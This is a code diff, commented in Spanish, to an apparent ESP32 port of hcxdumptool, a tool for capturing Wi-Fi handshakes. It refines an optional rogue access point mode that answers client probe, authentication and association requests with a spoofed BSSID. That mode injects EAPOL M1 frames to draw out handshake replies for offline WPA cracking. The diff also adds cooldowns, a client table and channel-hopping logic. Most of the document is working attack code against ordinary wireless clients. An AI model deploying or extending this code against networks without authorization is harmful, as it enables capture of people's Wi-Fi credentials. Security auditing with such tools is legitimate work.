@@ -46,9 +46,15 @@ extern "C" int ieee80211_raw_frame_sanity_check(int32_t arg, int32_t arg2, int32
 #define SNAPLEN          1024   /* pcapng snap length (bytes) */
 #define RX_QUEUE_LEN     24
 #define CHANNEL_DWELL_MS 250    /* tiempo por canal */
+#define CHANNEL_HOLD_MAX_MS 12000 /* tope duro de permanencia en un canal */
 #define CHANNEL_MIN      1
 #define CHANNEL_MAX      13     /* 2.4 GHz, incluye 12/13 (UE) */
 #define FLUSH_EVERY      64     /* flush a SD cada N paquetes */
+
+/* Secuencia de canal ponderada: prioriza los canales no solapados 1/6/11. */
+static const uint8_t CH_SEQ[] = {1,6,11, 2, 1,6,11, 3, 1,6,11, 4, 1,6,11, 5,
+                                 1,6,11, 7, 1,6,11, 8, 1,6,11, 9, 1,6,11, 10,
+                                 1,6,11, 12, 1,6,11, 13};
 
 #define SEEN_MAX         128    /* dedup de BSSIDs vistos (log de "nuevo AP") */
 
@@ -69,7 +75,9 @@ extern "C" int ieee80211_raw_frame_sanity_check(int32_t arg, int32_t arg2, int32
 /* distinto. No asumir que el cliente va a responder M2. Probar en hardware  */
 /* antes de usar esto. Ver también README.                                   */
 /*---------------------------------------------------------------------------*/
+#ifndef APLESS_ROGUE_AP
 #define APLESS_ROGUE_AP 0
+#endif
 
 /*---------------------------------------------------------------------------*/
 struct rx_pkt_t {
@@ -112,6 +120,18 @@ static uint8_t s_attackClientMac[6] = {0};
 /* hold de canal: al ver EAPOL, quedarnos en el canal para capturar M2/M3/M4 */
 static volatile bool     s_holdChannel = false;
 static volatile uint32_t s_holdUntil = 0;
+static volatile uint32_t s_holdStart = 0;
+
+/* arma/extiende el hold de canal. Llamar SOLO ante progreso real (cliente
+ * nuevo, M1 enviado o mensaje de handshake nuevo). El tope duro
+ * CHANNEL_HOLD_MAX_MS se aplica en loop(). */
+static void rogueHoldChannel(uint32_t dur)
+{
+    uint32_t now = millis();
+    if (!s_holdChannel) s_holdStart = now;
+    s_holdChannel = true;
+    s_holdUntil = now + dur;
+}
 
 #if APLESS_ROGUE_AP
 /* Rogue AP (AP-less real): estado y plantillas. Ver APLESS_ROGUE_AP arriba. */
@@ -123,13 +143,24 @@ static uint8_t  s_m1wpa2[128] = {0};
 static size_t   s_m1wpa1Len = 0;
 static size_t   s_m1wpa2Len = 0;
 
-/* estado mínimo por cliente (MAC, SSID, variante de seguridad) */
-#define ROGUE_CLIENT_MAX 16
+/* estado mínimo por cliente (MAC, SSID, variante de seguridad) + cooldowns */
+#define ROGUE_CLIENT_MAX 64
+#define ROGUE_RESP_COOLDOWN_MS 1000   /* probe y auth */
+#define ROGUE_M1_COOLDOWN_MS   2000   /* M1 (y assoc resp) */
+#define ROGUE_M1_MAX_PER_MIN   3      /* cap de M1 por cliente */
+#define ROGUE_M1_WINDOW_MS     60000  /* ventana del cap (1 min) */
 struct rogue_client_t {
     uint8_t mac[6];
     uint8_t essid[33];
     uint8_t essid_len;
     uint8_t variant;   /* 0=desconocido, 1=WPA1, 2=WPA2 */
+    uint32_t last_probe_ms;
+    uint32_t last_auth_ms;
+    uint32_t last_assoc_ms;
+    uint32_t last_m1_ms;
+    uint32_t last_seen_ms;
+    uint8_t  m1_count;
+    uint32_t m1_window_ms;
 };
 static rogue_client_t s_rogueClients[ROGUE_CLIENT_MAX];
 static int s_rogueClientCount = 0;
@@ -155,6 +186,7 @@ static volatile int  s_rogueTxLogR = 0;
 static bool     s_screenOn = true;
 static uint32_t s_lastActivity = 0;
 static volatile uint8_t  s_channel   = CHANNEL_MIN;
+static uint32_t s_channelTime[CHANNEL_MAX + 1] = {0};  /* ms por canal (1..13) */
 static String s_filename;
 
 /* dedup de BSSID para no spamear "nuevo AP" por cada beacon */
@@ -325,93 +357,134 @@ static void rogueApHandleFrame(const uint8_t *frame, uint16_t len)
     uint8_t type = (frame[0] >> 2) & 0x03;
     if (type != 0) return;   /* solo gestión */
     uint8_t subtype = (frame[0] >> 4) & 0x0F;
+
+    /* solo tramas iniciadas por un cliente (addr2 = cliente) */
+    if (subtype != 0x4 && subtype != 0xb && subtype != 0x0 && subtype != 0x2) return;
+
     const uint8_t *client = frame + 10;   /* addr2 = cliente */
+    uint32_t now = millis();
+
+    /* lookup-or-create de la entrada del cliente (LRU simple si la tabla está
+     * llena) y actualización de last_seen_ms. */
+    rogue_client_t *cl = nullptr;
+    for (int i = 0; i < s_rogueClientCount; i++) {
+        if (memcmp(s_rogueClients[i].mac, client, 6) == 0) {
+            cl = &s_rogueClients[i];
+            break;
+        }
+    }
+    bool isNew = false;
+    if (cl == nullptr) {
+        if (s_rogueClientCount < ROGUE_CLIENT_MAX) {
+            cl = &s_rogueClients[s_rogueClientCount++];
+        } else {
+            /* evictar la entrada con last_seen_ms más viejo */
+            int oldest = 0;
+            for (int i = 1; i < ROGUE_CLIENT_MAX; i++) {
+                if (s_rogueClients[i].last_seen_ms < s_rogueClients[oldest].last_seen_ms)
+                    oldest = i;
+            }
+            cl = &s_rogueClients[oldest];
+        }
+        memset(cl, 0, sizeof(*cl));
+        memcpy(cl->mac, client, 6);
+        isNew = true;
+    }
+    cl->last_seen_ms = now;
+
+    /* progreso real: un cliente nuevo justifica quedarse en el canal */
+    if (isNew) rogueHoldChannel(5000);
+
     uint8_t buf[160];
 
     if (subtype == 0x4) {
-        /* probe request dirigido a un SSID -> probe response + lock de canal */
+        /* probe request dirigido a un SSID -> probe response (con cooldown) */
         char ssid[33];
         int slen = extractSsid(frame, len, subtype, ssid, sizeof(ssid));
         if (slen <= 0) return;
+        if (now - cl->last_probe_ms < ROGUE_RESP_COOLDOWN_MS) return;
+        cl->last_probe_ms = now;
+
         size_t h = hcxpcap::buildMgmtHdr(buf, 0x5, client, s_rogueBssid, s_rogueBssid);
         size_t b = hcxpcap::buildProbeResp(buf + h, (const uint8_t *)ssid,
                                            (uint8_t)slen, s_channel);
         int rc = esp_wifi_80211_tx(WIFI_IF_STA, buf, h + b, false);
         rogueLogTx(0, rc);
         s_rogueProbeResp++;
-        s_holdChannel = true;
-        s_holdUntil = millis() + 5000;
     } else if (subtype == 0xb) {
-        /* auth (open) -> auth response */
+        /* auth (open) -> auth response (con cooldown) */
+        if (now - cl->last_auth_ms < ROGUE_RESP_COOLDOWN_MS) return;
+        cl->last_auth_ms = now;
+
         size_t h = hcxpcap::buildMgmtHdr(buf, 0xb, client, s_rogueBssid, s_rogueBssid);
         size_t b = hcxpcap::buildAuthResp(buf + h);
         int rc = esp_wifi_80211_tx(WIFI_IF_STA, buf, h + b, false);
         rogueLogTx(1, rc);
         s_rogueAuthResp++;
-        s_holdChannel = true;
-        s_holdUntil = millis() + 5000;
     } else if (subtype == 0x0 || subtype == 0x2) {
         /* (re)assoc request -> assoc response + EAPOL M1 (WPA1 vs WPA2) */
         uint8_t variant = assocReqVariant(frame, len);
 
-        size_t h = hcxpcap::buildMgmtHdr(buf, 0x1, client, s_rogueBssid, s_rogueBssid);
-        size_t b = hcxpcap::buildAssocResp(buf + h);
-        int rc = esp_wifi_80211_tx(WIFI_IF_STA, buf, h + b, false);
-        rogueLogTx(2, rc);
-        s_rogueAssocResp++;
+        /* assoc resp con cooldown (ROGUE_M1_COOLDOWN_MS) */
+        if (now - cl->last_assoc_ms >= ROGUE_M1_COOLDOWN_MS) {
+            cl->last_assoc_ms = now;
+            size_t h = hcxpcap::buildMgmtHdr(buf, 0x1, client, s_rogueBssid, s_rogueBssid);
+            size_t b = hcxpcap::buildAssocResp(buf + h);
+            int rc = esp_wifi_80211_tx(WIFI_IF_STA, buf, h + b, false);
+            rogueLogTx(2, rc);
+            s_rogueAssocResp++;
+        }
 
         /* EAPOL M1 como trama de DATOS (addr2 = BSSID spoofeado).
-         * ⚠️ inyección de datos NO verificada en ESP32-S3. */
-        uint8_t m1buf[160];
-        size_t mh = hcxpcap::buildDataHdr(m1buf, client, s_rogueBssid, s_rogueBssid);
-        const uint8_t *tmpl = (variant == 1) ? s_m1wpa1 : s_m1wpa2;
-        size_t tl = (variant == 1) ? s_m1wpa1Len : s_m1wpa2Len;
-        memcpy(m1buf + mh, tmpl, tl);
-        int rc2 = esp_wifi_80211_tx(WIFI_IF_STA, m1buf, mh + tl, false);
-        rogueLogTx(3, rc2);
-        s_rogueM1++;
+         * ⚠️ inyección de datos NO verificada en ESP32-S3.
+         * Cooldown + cap: máx ROGUE_M1_MAX_PER_MIN M1 por minuto y cliente. */
+        if (now - cl->last_m1_ms >= ROGUE_M1_COOLDOWN_MS) {
+            if (now - cl->m1_window_ms >= ROGUE_M1_WINDOW_MS) {
+                cl->m1_window_ms = now;
+                cl->m1_count = 0;
+            }
+            if (cl->m1_count < ROGUE_M1_MAX_PER_MIN) {
+                cl->last_m1_ms = now;
+                cl->m1_count++;
 
-        /* Guardar también el M1 (TX) en el pcapng: si el cliente responde M2,
-         * hcxpcapngtool necesita el ANonce de nuestro M1 para validar el
-         * handshake. Solo si el driver lo aceptó (rc==0). */
-        if (rc2 == ESP_OK) {
-            rx_pkt_t pkt;
-            pkt.ts_us    = (uint64_t)esp_timer_get_time();
-            pkt.freq_mhz = channelToFreq(s_channel);
-            pkt.rssi     = 0;
-            pkt.len      = (uint16_t)(mh + tl);
-            pkt.is_tx    = true;
-            memcpy(pkt.data, m1buf, mh + tl);
-            if (xQueueSend(s_rxQueue, &pkt, 0) != pdTRUE) {
-                s_dropped++;
+                uint8_t m1buf[160];
+                size_t mh = hcxpcap::buildDataHdr(m1buf, client, s_rogueBssid, s_rogueBssid);
+                const uint8_t *tmpl = (variant == 1) ? s_m1wpa1 : s_m1wpa2;
+                size_t tl = (variant == 1) ? s_m1wpa1Len : s_m1wpa2Len;
+                memcpy(m1buf + mh, tmpl, tl);
+                int rc2 = esp_wifi_80211_tx(WIFI_IF_STA, m1buf, mh + tl, false);
+                rogueLogTx(3, rc2);
+                s_rogueM1++;
+
+                /* progreso real: se envió un M1 -> re-armar el hold */
+                rogueHoldChannel(5000);
+
+                /* Guardar también el M1 (TX) en el pcapng: si el cliente
+                 * responde M2, hcxpcapngtool necesita el ANonce de nuestro
+                 * M1 para validar el handshake. Solo si rc==0. */
+                if (rc2 == ESP_OK) {
+                    rx_pkt_t pkt;
+                    pkt.ts_us    = (uint64_t)esp_timer_get_time();
+                    pkt.freq_mhz = channelToFreq(s_channel);
+                    pkt.rssi     = 0;
+                    pkt.len      = (uint16_t)(mh + tl);
+                    pkt.is_tx    = true;
+                    memcpy(pkt.data, m1buf, mh + tl);
+                    if (xQueueSend(s_rxQueue, &pkt, 0) != pdTRUE) {
+                        s_dropped++;
+                    }
+                }
             }
         }
 
-        /* estado mínimo por cliente */
-        rogue_client_t *cl = nullptr;
-        for (int i = 0; i < s_rogueClientCount; i++) {
-            if (memcmp(s_rogueClients[i].mac, client, 6) == 0) {
-                cl = &s_rogueClients[i];
-                break;
-            }
+        /* actualizar variante/SSID del cliente */
+        cl->variant = variant;
+        char ssid[33];
+        int slen = extractSsid(frame, len, subtype, ssid, sizeof(ssid));
+        if (slen > 0 && slen < (int)sizeof(cl->essid)) {
+            memcpy(cl->essid, ssid, slen);
+            cl->essid_len = (uint8_t)slen;
         }
-        if (cl == nullptr && s_rogueClientCount < ROGUE_CLIENT_MAX) {
-            cl = &s_rogueClients[s_rogueClientCount++];
-            memset(cl, 0, sizeof(*cl));
-            memcpy(cl->mac, client, 6);
-        }
-        if (cl != nullptr) {
-            cl->variant = variant;
-            char ssid[33];
-            int slen = extractSsid(frame, len, subtype, ssid, sizeof(ssid));
-            if (slen > 0 && slen < (int)sizeof(cl->essid)) {
-                memcpy(cl->essid, ssid, slen);
-                cl->essid_len = (uint8_t)slen;
-            }
-        }
-
-        s_holdChannel = true;
-        s_holdUntil = millis() + 5000;
     }
 }
 #endif /* APLESS_ROGUE_AP */
@@ -543,14 +616,12 @@ static void logEapol(const rx_pkt_t &pkt)
     hcxpcap::eapol_info_t info;
     if (!hcxpcap::parseEapol(pkt.data, pkt.len, info)) return;
 
-    /* mantener el canal (máx 25s, no extensible) para capturar el handshake */
-    if (!s_holdChannel) {
-        s_holdChannel = true;
-        s_holdUntil = millis() + 25000;
-    }
-
     /* dedup: no spamear reintentos del mismo par AP+cliente+handshake */
     if (eapolAlreadyLogged(info.mac_ap, info.mac_client, (uint8_t)info.handshake)) return;
+
+    /* mantener el canal SOLO ante un mensaje de handshake nuevo
+     * (acotado por CHANNEL_HOLD_MAX_MS en loop()). */
+    rogueHoldChannel(12000);
 
     char ap[18] = {0};
     char cli[18] = {0};
@@ -846,7 +917,7 @@ static String makeFilename()
 
 static void logInit()
 {
-    Serial.println("=== hcxdumptool-esp32 v0.2 ===");
+    Serial.println("=== hcxdumptool-esp32 v0.3 ===");
     Serial.printf("chip: %s rev=%u cores=%u\n",
                   ESP.getChipModel(), (unsigned)ESP.getChipRevision(),
                   (unsigned)ESP.getChipCores());
@@ -875,7 +946,7 @@ static void drawSplash()
     const char *z     = "ZerBea's";
     const char *by    = "for ESP32 by Teno";
     const char *wait  = "Please wait...";
-    const char *ver   = "v0.2";
+    const char *ver   = "v0.3";
 
     /* tamaño del título: lo más grande que cabe */
     int tsz = 0;
@@ -1096,6 +1167,8 @@ void loop()
     static uint32_t lastDraw  = 0;
     static uint32_t lastStats = 0;
     static uint32_t lastRxCount = 0;
+    static uint32_t lastCoverage = 0;
+    static uint8_t  chSeqIdx = 0;
     uint32_t now = millis();
 
 #if APLESS_ROGUE_AP
@@ -1124,12 +1197,18 @@ void loop()
         M5Cardputer.Display.sleep();
     }
 
-    /* channel hopping (pausado durante el hold de EAPOL) */
-    if (s_holdChannel && now >= s_holdUntil) s_holdChannel = false;
+    /* channel hopping (pausado durante el hold de EAPOL/rogue).
+     * El hold se libera por timeout o por el tope duro CHANNEL_HOLD_MAX_MS. */
+    if (s_holdChannel &&
+        (now >= s_holdUntil || (now - s_holdStart) >= CHANNEL_HOLD_MAX_MS)) {
+        s_holdChannel = false;
+    }
     if (!s_holdChannel && (now - lastHop >= CHANNEL_DWELL_MS)) {
+        /* acumular el tiempo de permanencia en el canal actual antes de hopear */
+        s_channelTime[s_channel] += (now - lastHop);
         lastHop = now;
-        uint8_t next = (s_channel >= CHANNEL_MAX) ? CHANNEL_MIN : s_channel + 1;
-        s_channel = next;
+        s_channel = CH_SEQ[chSeqIdx];
+        chSeqIdx = (uint8_t)((chSeqIdx + 1) % (sizeof(CH_SEQ) / sizeof(CH_SEQ[0])));
         esp_err_t e = esp_wifi_set_channel(s_channel, WIFI_SECOND_CHAN_NONE);
         if (e != ESP_OK) {
             Serial.printf("set_channel(%d): %s\n", s_channel, esp_err_to_name(e));
@@ -1175,6 +1254,16 @@ void loop()
                       (unsigned)s_dropped, (unsigned)s_writeErr, (unsigned)s_txOk, (unsigned)s_txFail,
                       (unsigned)uxQueueMessagesWaiting(s_rxQueue),
                       (unsigned)ESP.getFreeHeap());
+    }
+
+    /* telemetría de cobertura por canal (cada 30s) */
+    if (now - lastCoverage >= 30000) {
+        lastCoverage = now;
+        Serial.print("[coverage]");
+        for (int c = 1; c <= CHANNEL_MAX; c++) {
+            Serial.printf(" c%d=%u", c, (unsigned)s_channelTime[c]);
+        }
+        Serial.println();
     }
 
     /* status en pantalla (solo si está encendida) */
